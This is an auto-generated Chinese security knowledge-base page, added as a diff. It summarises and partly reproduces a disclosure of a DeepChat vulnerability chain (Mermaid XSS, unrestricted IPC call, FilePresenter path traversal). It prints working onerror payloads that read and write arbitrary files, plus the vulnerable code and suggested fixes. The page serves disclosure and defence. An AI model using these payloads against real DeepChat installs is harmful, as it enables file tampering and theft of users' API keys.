@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DeepChat FilePresenter 任意文件读取写入漏洞（可读取明文密钥） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>DeepChat FilePresenter 任意文件读取写入漏洞（可读取明文密钥）</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：DeepChat FilePresenter 任意文件读取写入漏洞(可读取明文 key)</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-28
+ · 作者：1341025112991831 · <a href="https://xz.aliyun.com/news/91468" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：DeepChat 是一个基于 Electron + Vue 3 + TypeScript 构建的开源 AI 聊天平台，支持多家云端与本地 LLM 提供商，具备 MCP（模型上下文协议）工具调用能力及多窗口/多标签架构。作者在先前分析该平台 MermaidArtifact 解析渲染漏洞的基础上继续深入挖掘，发现了 FilePresenter 组件中的任意文件读取/写入漏洞，并验证可读取用户配置的明文 LLM API Key，危害极大。漏洞已提交官方。
+
+时间线：作者此前已分析过 DeepChat 的 MermaidArtifact 解析渲染（XSS）漏洞；本次为在该漏洞基础上的后续深入挖掘，发现 FilePresenter 路径遍历漏洞并完成复现验证；漏洞已提交官方，文章于 2026-01-28 发布。
+
+攻击原理：该漏洞通过串联三个安全缺陷形成完整攻击链：
+1. XSS 注入点（入口，MermaidArtifact.vue 的 renderDiagram()）：直接将 props.block.content 赋值给 innerHTML，无任何验证过滤，攻击者可通过聊天内容注入 img onerror 等恶意 HTML 标签，在渲染进程中执行任意 JavaScript；
+2. IPC 越权调用（传播，presenter:call handler）：主进程根据名称动态调用任意 presenter 的任意方法，无权限验证，渲染进程可借此调用 filePresenter 的 readFile()/writeFile()；
+3. 路径遍历（Sink，FilePresenter.ts）：readFile()/writeFile() 对路径参数未做验证，直接 path.join(userDataPath, relativePath)，构造包含多个 ../ 的路径即可遍历至 userDataPath 目录之外的任意文件。
+
+攻击详情：
+- 复现环境：通过 pnpm run dev 启动开发环境；
+- 读取验证：在 DeepChat 聊天框输入包含恶意 Mermaid 图表的 antArtifact 内容，利用 onerror 事件执行 window.electron.ipcRenderer.invoke(&#39;presenter:call&#39;,&#39;filePresenter&#39;,&#39;readFile&#39;,&#39;../../../../../../../../../../../../tmp/1.txt&#39;)，成功弹出 /tmp/1.txt 的内容；
+- 写入验证：修改 payload 调用 writeFile，向 /tmp/test.txt 写入任意内容并验证成功；
+- 危害升级：可进一步读取用户配置的明文 API Key（作者出于安全考虑未放出该 payload），造成密钥泄露；
+- 完整链路：聊天框输入恶意 antArtifact → innerHTML 注入 → 浏览器解析触发 img onerror → JavaScript 执行 IPC 调用 → 主进程动态调用 filePresenter.readFile → path.join 路径遍历 → fs.readFile 读取任意文件 → 内容回传渲染进程展示。
+
+攻击特征：
+- 漏洞类型：CWE-22（路径遍历）叠加 CWE-79（XSS）与 IPC 越权调用，属于多漏洞组合利用；
+- 攻击面：AI 聊天应用特有的内容渲染管道——聊天/artifact 内容未经净化即通过 innerHTML 渲染，是 LLM 客户端应用的典型攻击面；
+- 信任边界突破：从 Electron 沙箱化的渲染进程突破至主进程的完整文件系统读写能力，属于应用内权限边界逃逸；
+- 目标资产：明文存储的 LLM API Key 及本地任意敏感文件，可导致密钥泄露及进一步滥用；
+- 修复方案：拒绝包含 .. 的路径；使用 path.resolve 解析后校验路径必须位于 userDataPath 之内（前缀匹配）；遵循 Electron Security Checklist 的 IPC 权限最小化原则。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:37:28</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>DeepChat FilePresenter 任意文件读取写入漏洞(可读取明文 key)</p>
+    <div class="analysis" style="white-space:pre-wrap;">DeepChat FilePresenter 任意文件读取写入漏洞(可读取明文 key)
+前言
+在之前分析这个解析渲染漏洞的时候，就感觉很新奇，然后再去挖掘了一下，没想道挖掘到了一个任意文件读取和写入漏洞，但是毕竟是一个大模型的应用，那么 key 的话就必不可少了，找了一会找到了，然后调试过后还真可以读取到 key，危害也是特别的大，漏洞已经提交给官方
+漏洞描述
+DeepChat 是一个功能丰富的开源 AI 聊天平台，基于 Electron + Vue 3 + TypeScript 构建。它支持多个云端和本地 LLM 提供商，具备高级 MCP（模型上下文协议）工具调用能力，以及多窗口/多标签架构。
+这个漏洞存在于 FilePresenter 组件的文件读写功能中。由于
+readFile()
+和
+writeFile()
+方法对路径参数没有进行充分验证，我们可以通过构造包含
+../
+的路径遍历序列，读取或写入
+userDataPath
+目录之外的任意文件。结合 MermaidArtifact XSS 漏洞，我们可以在渲染进程中通过 IPC 调用触发此漏洞，实现完整的文件系统访问。
+环境搭建
+到对应的目录下面
+pnpm run dev
+漏洞复现
+先在 1.txt 中写一些东西
+在 DeepChat 聊天框中输入以下内容，通过 MermaidArtifact XSS 触发 IPC 调用：
+&lt;antArtifact identifier=&#34;path-traversal&#34; type=&#34;application/vnd.ant.mermaid&#34; title=&#34;Test&#34;&gt;
+graph TD
+A[&#34;&lt;img src=x onerror=window.P=function(){window.electron.ipcRenderer.invoke(&#39;presenter:call&#39;,&#39;filePresenter&#39;,&#39;readFile&#39;,&#39;../../../../../../../../../../../../tmp/1.txt&#39;).then(function(r){alert(r.substring(0,300))})};setTimeout(window.P,100)&gt;&#34;]
+&lt;/antArtifact&gt;
+利用 MermaidArtifact 的
+innerHTML
+注入点触发 XSS
+通过
+window.electron.ipcRenderer.invoke()
+调用主进程的
+filePresenter.readFile()
+路径参数使用多个
+../
+遍历到
+/tmp/1.txt
+可以看见正好弹出了我们的内容
+当然我们也可以写文件
+修改 payload 测试文件写入：
+&lt;antArtifact identifier=&#34;write-test&#34; type=&#34;application/vnd.ant.mermaid&#34; title=&#34;Test&#34;&gt;
+graph TD
+A[&#34;&lt;img src=x onerror=window.W=function(){window.electron.ipcRenderer.invoke(&#39;presenter:call&#39;,&#39;filePresenter&#39;,&#39;writeFile&#39;,{path:&#39;../../../../../../../../../../../../tmp/test.txt&#39;,content:&#39;先知社区yyds&#39;}).then(function(){alert(&#39;写入成功&#39;)})};setTimeout(window.W,100)&gt;&#34;]
+&lt;/antArtifact&gt;
+我们查看内容
+当然也可以读取用户配置的 key
+就不放 payload 了，总感觉很危险
+漏洞分析
+关键代码分析
+因为之前分析过了，这里只分析非常关键的部分
+ENTRY POINT（入口点）
+文件:
+src/renderer/src/components/artifacts/MermaidArtifact.vue
+函数:
+renderDiagram()
+我们控制的输入:
+props.block.content
+（Mermaid 图表内容）
+验证/过滤: 无，直接使用
+innerHTML
+代码：
+&lt;script setup lang=&#34;ts&#34;&gt;
+import { ref, watch, nextTick } from &#39;vue&#39;
+import mermaid from &#39;mermaid&#39;
+
+const props = defineProps&lt;{
+  block: {
+    content: string
+  }
+}&gt;()
+
+const mermaidRef = ref&lt;HTMLDivElement&gt;()
+
+const renderDiagram = async () =&gt; {
+  if (!mermaidRef.value || !props.block.content) return
+  try {
+    mermaidRef.value.innerHTML = props.block.content 
+    await mermaid.run({ nodes: [mermaidRef.value] })
+  } catch (error) {
+    console.error(&#39;Failed to render mermaid diagram:&#39;, error)
+  }
+}
+&lt;/script&gt;
+我们利用
+innerHTML
+注入恶意 HTML 标签（如
+&lt;img onerror=...&gt;
+），在
+onerror
+事件中执行 JavaScript 代码
+↓
+PROPAGATION（传播路径）
+文件:
+src/main/presenter/index.ts
+函数: IPC handler
+presenter:call
+数据变换: 渲染进程通过 IPC 调用主进程方法
+验证/过滤: 无，动态调用任意 presenter 方法
+代码：
+ipcMain.handle(
+  &#39;presenter:call&#39;,
+  (event: IpcMainInvokeEvent, name: string, method: string, ...payloads: unknown[]) =&gt; {
+    try {
+      const webContentsId = event.sender.id
+      const tabId = presenter.tabPresenter.getTabIdByWebContentsId(webContentsId)
+      const windowId = presenter.tabPresenter.getWindowIdByWebContentsId(webContentsId)
+
+      const context: IPCCallContext = {
+        tabId,
+        windowId,
+        webContentsId,
+        presenterName: name,
+        methodName: meth
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
